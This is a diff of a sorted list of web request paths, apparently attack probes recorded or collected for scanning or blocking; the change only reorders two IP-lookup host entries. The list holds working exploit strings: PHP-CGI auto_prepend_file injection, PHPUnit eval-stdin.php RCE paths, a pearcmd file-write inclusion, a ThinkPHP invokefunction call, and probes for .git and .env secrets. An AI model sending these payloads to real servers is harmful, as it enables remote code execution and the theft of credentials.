@@ -309,7 +309,9 @@ manage/account/login
 .docker/.env
 ?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 admin/index.html
+api.ipinfo.io:443
 hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
+icanhazip.com:443
 index.php?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input
 laravel/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php
@@ -330,7 +332,6 @@ zend/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .git/index
 V2/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 admin/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
-api.ipinfo.io:443
 api/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 app/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 apps/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
@@ -340,7 +341,6 @@ cms/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 crm/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 demo/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 files/
-icanhazip.com:443
 index.php?lang=../../../../../../../../tmp/index1
 index.php?lang=../../../../../../../../usr/local/lib/php/pearcmd&+config-create+/&/<?echo(md5("hi"));?>+/tmp/index1.php
 index.php?s=/index/\think\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=Hello
